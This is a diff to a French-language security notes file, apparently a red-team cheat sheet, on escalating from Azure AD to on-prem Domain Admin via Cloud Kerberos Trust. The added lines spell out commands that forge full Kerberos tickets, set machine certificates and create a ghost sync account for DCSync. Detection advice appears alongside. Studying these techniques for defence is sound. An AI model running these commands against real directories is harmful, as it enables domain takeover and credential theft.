@@ -33,5 +33,7 @@ sections:
       - "**Parade** : traiter AZUREADKERBEROS comme Tier 0, surveiller les 4768/4769 le concernant, surveiller le SID History."
   - titre: Outils
     points:
-      - "`roadtx` — jetons et TGT partiels côté cloud"
-      - "Référence : dirkjanm.io, « Obtaining Domain Admin from Azure AD via Cloud Kerberos Trust »"
+
+      - "`roadtx gettokens -u admin@tenant.onmicrosoft.com -p mdp -r aadgraph` (Global Admin ou Hybrid Identity Admin), puis les scripts de dirkjanm/ROADtools_hybrid : `python modifyuser.py -a <objet_sync> -sid <SID_nouveau_compte> -sam newsamname` et `python partialtofulltgt.py DOMAINE.LAB/hybrid -f roadtx.prt` — le TGT partiel devient complet."
+      - "`python setcert.py 10.0.1.1 -t 'POSTE01$' -u 'DOMAINE\\POSTE01$' -p <mdp_machine>` pose un certificat de compte machine ; `python createsynaccount.py -i Sync_AADCONNECTSERVER_<guid>` crée un compte de synchronisation fantôme : DCSync depuis le cloud."
+      - "Condition : le DC voit `login.microsoftonline.com` (ligne de mire) et l'objet ordinateur synchronisé garde son SID on-prem ; variante AADInternals `Set-AADIntAzureADObject` pour réécrire le `msDS-KeyCredentialLink`."
